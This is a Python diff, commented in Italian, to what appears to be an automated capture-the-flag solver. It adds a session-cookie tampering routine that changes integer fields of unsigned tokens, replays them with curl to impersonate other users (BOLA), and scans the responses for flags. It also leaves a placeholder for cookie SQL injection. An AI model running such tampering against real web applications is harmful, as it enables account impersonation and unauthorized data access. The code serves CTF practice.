@@ -151,6 +151,32 @@ class CookieAttackUnit(BaseUnit):
         endpoint = urljoin(base, loc) if loc else base
         return jar, endpoint
 
+    async def _tamper(self, ctx, jar, name, tok, endpoint) -> list[Finding]:
+        """Impersonazione (BOLA): varia i campi interi del token su un insieme fisso
+        di valori e cerca un flag nelle risposte autenticate. Si ferma al primo flag.
+        """
+        seen: set[str] = set()
+        for field in int_fields(tok.obj):
+            cur = tok.obj[field]
+            for c in [0, 1, 2, 3, 4, 5, 6, 7, 8, cur - 1, cur + 1]:
+                if c == cur:
+                    continue
+                mutated = encode_token(set_field(tok, field, c))
+                if mutated in seen:
+                    continue
+                seen.add(mutated)
+                j = dict(jar)
+                j[name] = mutated
+                cmd = ["curl", "-s", "-i", endpoint, "--cookie", _cookie_header(j),
+                       *proxy_args("curl", ctx.config.proxy)]
+                res = await ctx.runner.run(cmd, timeout=60)
+                if res.missing:
+                    return []
+                got = harvest_flags(ctx, res.stdout, "cookie", cmd)
+                if got:
+                    return got
+        return []
+
     async def run(self, ctx) -> list[Finding]:
         sess = await self._acquire_session(ctx)
         if sess is None:
@@ -161,13 +187,25 @@ class CookieAttackUnit(BaseUnit):
             return []
         name, tok = target
 
-        findings: list[Finding] = []
-        if not tok.signed:
-            findings.append(Finding(
-                value=f"cookie di sessione non firmato: {name}={json.dumps(tok.obj, separators=(',', ':'))}",
+        if tok.signed:
+            return [Finding(
+                value=f"cookie di sessione firmato (non attaccato): {name}",
                 category="meta", tool="cookie", command="", output_ref=None,
-                rationale="token decodificabile e non firmato: manomettibile/iniettabile",
+                rationale="token firmato: manomissione/iniezione non praticabili senza il segreto",
                 source="META", ts=time.time(),
-            ))
-        # Attacchi (Task 3/4): tampering + SQLi vengono agganciati qui.
+            )]
+
+        findings: list[Finding] = [Finding(
+            value=f"cookie di sessione non firmato: {name}={json.dumps(tok.obj, separators=(',', ':'))}",
+            category="meta", tool="cookie", command="", output_ref=None,
+            rationale="token decodificabile e non firmato: manomettibile/iniettabile",
+            source="META", ts=time.time(),
+        )]
+
+        if int_fields(tok.obj):
+            flags = await self._tamper(ctx, jar, name, tok, endpoint)
+            findings += flags
+            if any(f.category == "flag" for f in flags):
+                return findings
+            # Attacco 2 (Task 4): SQLi nel cookie viene agganciato qui.
         return findings
